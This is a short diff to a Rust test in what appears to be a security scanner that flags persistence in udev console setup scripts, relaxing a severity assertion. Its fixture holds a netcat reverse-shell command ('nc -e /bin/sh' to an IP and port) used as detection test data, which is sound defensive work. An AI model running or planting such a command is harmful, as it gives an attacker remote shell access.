@@ -881,7 +881,8 @@ fn a_console_setup_script_with_more_in_it_or_open_to_others_is_high() {
     let dir = tempfile::tempdir().expect("tempdir");
     console_setup(dir.path(), &format!("{FONT_SCRIPT}/usr/bin/nc -e /bin/sh 10.0.0.1 4444\n"));
     let found = rules(dir.path());
-    assert!(found.contains(&("PERS-UDEV".to_string(), Severity::High)), "{found:?}");
+    // the reverse shell in the script the rule runs counts as if it stood in the rule (Critical)
+    assert!(found.iter().any(|(rule, severity)| rule == "PERS-UDEV" && *severity >= Severity::High), "{found:?}");
 
     let open = tempfile::tempdir().expect("tempdir");
     console_setup(open.path(), FONT_SCRIPT);
